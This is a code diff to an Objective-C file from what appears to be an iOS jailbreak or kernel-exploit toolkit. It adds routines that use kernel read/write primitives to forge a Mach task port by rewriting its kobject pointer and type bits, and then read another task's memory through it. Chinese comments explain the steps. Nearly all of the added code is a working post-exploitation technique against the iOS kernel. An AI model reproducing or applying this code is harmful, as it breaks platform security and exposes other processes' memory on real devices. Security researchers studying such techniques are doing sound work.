@@ -11,6 +11,7 @@
 #import "vfs.h"
 #import "vnode.h"
 #import <mach/mach.h>
+#import <mach/mach_vm.h>
 #import <fcntl.h>
 #import <unistd.h>
 
@@ -224,7 +225,7 @@ static void uu_seed_kernelcache(void) {
         return NO;
     }
     memcpy(buffer, (void *)(uintptr_t)sh.localAddress, 0x1000);
-    mach_vm_deallocate(mach_task_self(), (mach_vm_address_t)sh.localAddress, 0x1000);
+    vm_deallocate(mach_task_self(), (vm_address_t)sh.localAddress, 0x1000);
     if (sh.port) mach_port_deallocate(mach_task_self(), (mach_port_t)sh.port);
     return YES;
 }
@@ -381,6 +382,65 @@ static void uu_seed_kernelcache(void) {
         [[NSFileManager defaultManager] removeItemAtPath:part error:nil];
     }
     return ok;
+}
+
+#pragma mark - 任务端口（匿名堆读）
+
+static uint64_t gForgedIPC = 0;
+static uint64_t gForgedOrigKobject = 0;
+static uint32_t gForgedOrigBits = 0;
+
+- (uint32_t)createTaskPortForTask:(uint64_t)task {
+    if (!ds_is_ready() || !task) return 0;
+    mach_port_t port = MACH_PORT_NULL;
+    kern_return_t kr = mach_port_allocate(mach_task_self(), MACH_PORT_RIGHT_RECEIVE, &port);
+    if (kr != KERN_SUCCESS) return 0;
+
+    uint64_t ipc = task_get_ipc_port_object(task_self(), port);
+    if (!ipc) {
+        mach_port_deallocate(mach_task_self(), port);
+        return 0;
+    }
+    // 只改一个端口：ip_kobject -> target task，io_bits 的 type 改成 IKOT_TASK(2)。
+    // 读路径（mach_vm_read_overwrite）只走 convert_port_to_task，不碰 UI/异常端口。
+    uint64_t origK = ds_kread64(ipc + off_ipc_port_ip_kobject);
+    uint32_t origB = ds_kread32(ipc);
+    gForgedIPC = ipc;
+    gForgedOrigKobject = origK;
+    gForgedOrigBits = origB;
+    ds_kwrite64(ipc + off_ipc_port_ip_kobject, task);
+    ds_kwrite32(ipc, (origB & ~0xffu) | 2u);
+    uu_trace("bridge: forged task port created");
+    return (uint32_t)port;
+}
+
+- (NSData *)readWithTaskPort:(uint32_t)port address:(uint64_t)address size:(uint64_t)size {
+    if (!port || !address || size == 0 || size > (64u << 20)) return nil;
+    void *buf = malloc((size_t)size);
+    if (!buf) return nil;
+    mach_vm_size_t out = 0;
+    kern_return_t kr = mach_vm_read_overwrite((mach_port_t)port,
+                                              (mach_vm_address_t)address,
+                                              (mach_vm_size_t)size,
+                                              (mach_vm_address_t)(uintptr_t)buf,
+                                              &out);
+    if (kr != KERN_SUCCESS) {
+        free(buf);
+        return nil;
+    }
+    NSData *data = [NSData dataWithBytes:buf length:(NSUInteger)out];
+    free(buf);
+    return data;
+}
+
+- (void)destroyTaskPort:(uint32_t)port {
+    if (!port) return;
+    if (gForgedIPC) {
+        ds_kwrite64(gForgedIPC + off_ipc_port_ip_kobject, gForgedOrigKobject);
+        ds_kwrite32(gForgedIPC, gForgedOrigBits);
+        gForgedIPC = 0;
+    }
+    mach_port_deallocate(mach_task_self(), (mach_port_t)port);
 }
 
 @end
